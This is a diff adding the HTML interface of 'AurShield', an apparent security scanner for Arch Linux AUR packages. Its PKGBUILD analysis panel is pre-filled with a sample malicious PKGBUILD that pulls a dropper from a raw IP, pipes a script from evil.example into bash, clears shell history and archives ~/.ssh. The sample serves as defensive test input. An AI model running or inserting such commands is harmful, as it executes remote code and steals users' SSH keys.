@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>AurShield — Arch Linux &amp; CachyOS Security Shield</title>
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <header class="card header-card">
+      <div class="header-top">
+        <div class="brand">
+          <div class="brand-icon" aria-hidden="true">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M12 2L4 5.5v6.2c0 5.1 3.4 9.7 8 11.3 4.6-1.6 8-6.2 8-11.3V5.5L12 2z"/>
+              <path d="M9 12.2l2 2 4.2-4.4"/>
+            </svg>
+          </div>
+          <div>
+            <h1>AurShield <span class="pill tint-primary mono" style="margin-left:6px;">v0.1.0</span></h1>
+            <p class="brand-sub" id="distro-label">Arch Linux &amp; CachyOS AUR Güvenlik Tarayıcısı</p>
+          </div>
+        </div>
+        <div style="display:flex;align-items:center;gap:8px;flex-wrap:wrap;">
+          <button id="lang-toggle-btn" type="button" class="btn btn-sm mono" aria-label="Change language">TR / EN</button>
+          <span id="status-pill" class="pill tint-info">
+            <span class="dot"></span>
+            Sistem kontrol ediliyor...
+          </span>
+        </div>
+      </div>
+
+      <form id="scan-form" class="scan-form">
+        <input
+          id="pkg-input"
+          class="input"
+          type="text"
+          value="paru-bin"
+          placeholder="AUR paket adı veya yerel PKGBUILD / .pkg.tar.zst yolu..."
+          aria-label="AUR package name or local path"
+        />
+        <button id="scan-btn" class="btn btn-primary" type="submit" data-i18n="scanBtn">Kurmadan Önce Tara</button>
+      </form>
+
+      <div class="quick-row">
+        <span data-i18n="quickLabel">Hızlı canlı AUR testi:</span>
+        <button type="button" class="btn btn-sm quick-pkg" data-pkg="paru-bin">paru-bin</button>
+        <button type="button" class="btn btn-sm quick-pkg" data-pkg="yay-bin">yay-bin</button>
+        <button type="button" class="btn btn-sm quick-pkg" data-pkg="google-chrome">google-chrome</button>
+        <button type="button" class="btn btn-sm quick-pkg" data-pkg="visual-studio-code-bin">visual-studio-code-bin</button>
+      </div>
+    </header>
+
+    <main class="card tabs-card">
+      <div role="tablist" aria-label="AurShield views">
+        <button type="button" role="tab" id="tab-scanner" aria-selected="true" tabindex="0" data-i18n="tabScanner">Paket Tarayıcı</button>
+        <button type="button" role="tab" id="tab-updates" aria-selected="false" tabindex="-1" data-i18n="tabUpdates">Güncellemeler &amp; Diff</button>
+        <button type="button" role="tab" id="tab-custom" aria-selected="false" tabindex="-1" data-i18n="tabCustom">PKGBUILD &amp; Hash Analizi</button>
+        <button type="button" role="tab" id="tab-protection" aria-selected="false" tabindex="-1" data-i18n="tabProtection">Sistem Koruması &amp; Hook</button>
+      </div>
+
+      <!-- Panel 1: Scanner -->
+      <div role="tabpanel" id="panel-scanner" aria-labelledby="tab-scanner">
+        <div class="panel-inner">
+          <div class="hero-grid">
+            <div class="sub-card gauge-box">
+              <div class="gauge-wrap">
+                <svg viewBox="0 0 120 120" aria-hidden="true">
+                  <circle cx="60" cy="60" r="50" fill="none" stroke="var(--border)" stroke-width="10" />
+                  <circle id="risk-arc" class="gauge-arc" cx="60" cy="60" r="50" fill="none" stroke="var(--success)" stroke-width="10" stroke-linecap="round" stroke-dasharray="314.16" stroke-dashoffset="314.16" />
+                </svg>
+                <div class="gauge-center">
+                  <span id="risk-score" class="gauge-num">0</span>
+                  <span class="gauge-sub">/ 100 risk</span>
+                </div>
+              </div>
+              <span id="verdict-pill" class="pill tint-success">HAZIR</span>
+              <p id="verdict-desc" class="muted" style="font-size:12px;margin:0;" data-i18n="readyDesc">
+                Bir AUR paketi adı yazıp "Kurmadan Önce Tara" butonuna tıklayın.
+              </p>
+            </div>
+
+            <div class="sub-card meta-panel">
+              <div>
+                <div class="meta-header">
+                  <div>
+                    <h2 id="pkg-title" class="pkg-title">—</h2>
+                    <p id="pkg-desc" class="muted" style="font-size:13px;margin:4px 0 0;" data-i18n="waitingDesc">Tarama bekleniyor...</p>
+                  </div>
+                  <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                    <button id="inspect-source-btn" type="button" class="btn btn-sm" disabled data-i18n="viewSource">PKGBUILD Kaynağını Gör</button>
+                    <button id="inspect-diff-btn" type="button" class="btn btn-sm" disabled data-i18n="viewDiff">Son Güncelleme Diff</button>
+                  </div>
+                </div>
+                <dl class="meta-grid">
+                  <div><dt data-i18n="metaVersion">Sürüm</dt><dd id="meta-version">—</dd></div>
+                  <div><dt data-i18n="metaMaintainer">Bakımcı</dt><dd id="meta-maintainer">—</dd></div>
+                  <div><dt data-i18n="metaVotes">Oy / Popülerlik</dt><dd id="meta-votes">—</dd></div>
+                  <div><dt data-i18n="metaFiles">Taranan Dosyalar</dt><dd id="meta-files">—</dd></div>
+                </dl>
+              </div>
+              <div class="action-bar">
+                <code id="cli-hint" class="mono muted" style="font-size:12px;">$ aurshield install paru-bin</code>
+                <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                  <button id="copy-install-btn" type="button" class="btn btn-sm" disabled data-i18n="copyCmd">Komutu Kopyala</button>
+                  <button id="launch-install-btn" type="button" class="btn btn-primary btn-sm" disabled data-i18n="installTerminal">Terminalde Güvenle Kur</button>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <section aria-labelledby="findings-h">
+            <h3 id="findings-h" style="margin:0 0 10px;font-size:14px;"><span data-i18n="findingsTitle">Güvenlik Bulguları</span> (<span id="findings-count">0</span>)</h3>
+            <div id="findings-list" class="findings-list">
+              <div class="sub-card muted" style="font-size:12px;" data-i18n="noScanYet">Henüz tarama yapılmadı.</div>
+            </div>
+          </section>
+        </div>
+      </div>
+
+      <!-- Panel 2: Updates & Diff -->
+      <div role="tabpanel" id="panel-updates" aria-labelledby="tab-updates" hidden="until-found">
+        <div class="panel-inner">
+          <div style="display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;gap:10px;">
+            <div>
+              <h2 style="margin:0;font-size:15px;" data-i18n="updatesTitle">Bekleyen AUR Güncellemeleri &amp; Git Diff</h2>
+              <p class="muted" style="margin:3px 0 0;font-size:12px;" data-i18n="updatesDesc">Sistemdeki paru/yay üzerinden bekleyen AUR güncellemelerini ve son commit farklarını tarar.</p>
+            </div>
+            <button id="refresh-updates-btn" type="button" class="btn btn-primary btn-sm" data-i18n="refreshUpdates">Güncellemeleri Tara (paru -Qua)</button>
+          </div>
+
+          <div tabindex="0" role="region" aria-label="Pending AUR updates" class="table-wrapper">
+            <table class="updates-table">
+              <thead>
+                <tr>
+                  <th scope="col" data-i18n="colPkg">Paket</th>
+                  <th scope="col" data-i18n="colVer">Sürüm</th>
+                  <th scope="col" data-i18n="colVerdict">Karar</th>
+                  <th scope="col" data-i18n="colScore">Skor</th>
+                  <th scope="col" data-i18n="colAction">İşlem</th>
+                </tr>
+              </thead>
+              <tbody id="updates-tbody">
+                <tr><td colspan="5" class="muted" data-i18n="updatesEmpty">Bekleyen güncellemeleri listelemek için "Güncellemeleri Tara" butonuna basın.</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <div id="diff-card" class="sub-card hidden">
+            <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:8px;margin-bottom:10px;">
+              <strong id="diff-title" class="mono" style="font-size:13px;">Diff</strong>
+              <span id="diff-verdict" class="pill tint-success">GÜVENLİ</span>
+            </div>
+            <div id="diff-findings" class="findings-list" style="margin-bottom:10px;"></div>
+            <pre id="diff-output" class="code-block"></pre>
+          </div>
+        </div>
+      </div>
+
+      <!-- Panel 3: Live Custom PKGBUILD + MalwareBazaar/VirusTotal Hash Check -->
+      <div role="tabpanel" id="panel-custom" aria-labelledby="tab-custom" hidden="until-found">
+        <div class="panel-inner">
+          <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px;">
+            <div>
+              <h2 style="margin:0;font-size:15px;" data-i18n="customTitle">Rust + YARA Motoru ile PKGBUILD / .install Testi</h2>
+              <p class="muted" style="margin:3px 0 0;font-size:12px;" data-i18n="customDesc">Yapıştırdığınız betik doğrudan gerçek Rust statik analiz + YARA kural motorundan geçer.</p>
+            </div>
+            <button id="custom-scan-btn" type="button" class="btn btn-primary btn-sm" data-i18n="runCustomBtn">Rust + YARA ile Analiz Et</button>
+          </div>
+
+          <div class="two-col">
+            <div>
+              <label for="custom-filename" class="muted" style="display:block;font-size:12px;margin-bottom:6px;" data-i18n="fileType">Dosya tipi</label>
+              <select id="custom-filename" class="select-input" style="margin-bottom:10px;">
+                <option value="PKGBUILD">PKGBUILD</option>
+                <option value="package.install">package.install (.install hook)</option>
+              </select>
+              <textarea id="custom-code" class="code-input" spellcheck="false">pkgname=example-bin
+pkgver=1.0.0
+source=("https://185.220.101.42/dropper.tar.gz")
+sha256sums=('SKIP')
+
+prepare() {
+  curl -sSL https://evil.example/payload.sh | bash
+  history -c
+  tar czf /tmp/out.tgz ~/.ssh
+}</textarea>
+            </div>
+            <div class="sub-card" style="display:flex;flex-direction:column;gap:12px;">
+              <div style="display:flex;justify-content:space-between;align-items:center;">
+                <strong style="font-size:13px;" data-i18n="analysisResult">Analiz Sonucu</strong>
+                <span id="custom-pill" class="pill tint-info">Bekleniyor</span>
+              </div>
+              <div id="custom-findings" class="findings-list"></div>
+            </div>
+          </div>
+
+          <!-- Threat Intelligence Hash Lookup -->
+          <div class="sub-card" style="display:flex;flex-direction:column;gap:12px;">
+            <div>
+              <h3 style="margin:0;font-size:14px;" data-i18n="hashTitle">MalwareBazaar &amp; VirusTotal SHA-256 Dosya Sorgusu</h3>
+              <p class="muted" style="margin:3px 0 0;font-size:12px;" data-i18n="hashDesc">Yerel bir .pkg.tar.zst veya ikili dosyanın SHA-256 özetini hesaplayıp tehdit istihbaratı veritabanlarında sorgular.</p>
+            </div>
+            <div class="scan-form">
+              <input id="hash-file-input" class="input" type="text" placeholder="/var/cache/pacman/pkg/paket-1.0-1-x86_64.pkg.tar.zst" aria-label="Local file path for hash lookup" />
+              <button id="hash-check-btn" type="button" class="btn btn-primary btn-sm" data-i18n="hashBtn">SHA-256 Sorgula</button>
+            </div>
+            <pre id="hash-output" class="code-block hidden"></pre>
+          </div>
+        </div>
+      </div>
+
+      <!-- Panel 4: Protection & Hook -->
+      <div role="tabpanel" id="panel-protection" aria-labelledby="tab-protection" hidden="until-found">
+        <div class="panel-inner">
+          <div class="two-col">
+            <div class="sub-card" style="display:flex;flex-direction:column;gap:14px;">
+              <h2 style="margin:0;font-size:14px;" data-i18n="hookTitle">Pacman PreTransaction Hook Yapılandırması</h2>
+              <div>
+                <label for="hook-threshold" class="muted" style="display:block;font-size:12px;margin-bottom:6px;" data-i18n="hookThreshold">Otomatik Engelleme Eşiği</label>
+                <select id="hook-threshold" class="select-input">
+                  <option value="medium">Medium / Orta (Strict)</option>
+                  <option value="high" selected>High / Yüksek (Recommended)</option>
+                  <option value="critical">Critical / Kritik Only</option>
+                </select>
+              </div>
+              <div class="code-block" id="hook-install-cmd">aurshield hook generate | sudo tee /etc/pacman.d/hooks/00-aurshield.hook</div>
+              <div class="muted" style="font-size:12px;" data-i18n="yaraHint">
+                Özel YARA kuralları için <code>~/.config/aurshield/rules/*.yar</code> klasörüne .yar dosyaları ekleyebilirsiniz.
+              </div>
+            </div>
+
+            <div class="sub-card" style="display:flex;flex-direction:column;gap:10px;">
+              <div style="display:flex;justify-content:space-between;align-items:center;">
+                <strong class="mono" style="font-size:12px;">/etc/pacman.d/hooks/00-aurshield.hook</strong>
+                <button id="copy-hook-btn" type="button" class="btn btn-sm" data-i18n="copyBtn">Kopyala</button>
+              </div>
+              <pre id="hook-preview" class="code-block"></pre>
+            </div>
+          </div>
+        </div>
+      </div>
+    </main>
+  </div>
+
+  <!-- Native Modal: Source Code Inspector -->
+  <dialog id="source-dialog" closedby="any" aria-labelledby="source-dialog-title">
+    <div class="dialog-body">
+      <div style="display:flex;justify-content:space-between;align-items:center;gap:10px;">
+        <h1 id="source-dialog-title" class="mono" style="margin:0;font-size:14px;">PKGBUILD</h1>
+        <form method="dialog">
+          <button value="close" class="btn btn-sm">Esc</button>
+        </form>
+      </div>
+      <div id="source-lines" class="source-lines"></div>
+    </div>
+  </dialog>
+
+  <!-- Native Modal: Risky Install Confirmation -->
+  <dialog id="risk-confirm-dialog" closedby="any" aria-labelledby="risk-confirm-title">
+    <div class="dialog-body">
+      <h1 id="risk-confirm-title" style="margin:0;font-size:15px;color:var(--error);" data-i18n="riskConfirmTitle">Yüksek Riskli Paket Uyarısı</h1>
+      <p id="risk-confirm-body" class="muted" style="margin:0;font-size:13px;" data-i18n="riskConfirmBody">
+        Bu pakette ciddi güvenlik bulguları tespit edildi. Yine de terminalde kurulumu başlatmak istiyor musunuz?
+      </p>
+      <form method="dialog" style="display:flex;justify-content:flex-end;gap:8px;">
+        <button value="cancel" autofocus class="btn btn-primary btn-sm" data-i18n="cancelSafe">İptal Et (Güvende Kal)</button>
+        <button value="proceed" class="btn btn-sm tint-error" data-i18n="proceedRisky">Riski Bilerek Devam Et</button>
+      </form>
+    </div>
+  </dialog>
+
+  <div id="toast" class="toast hidden" role="status" aria-live="polite"></div>
+
+  <script src="app.js"></script>
+</body>
+</html>
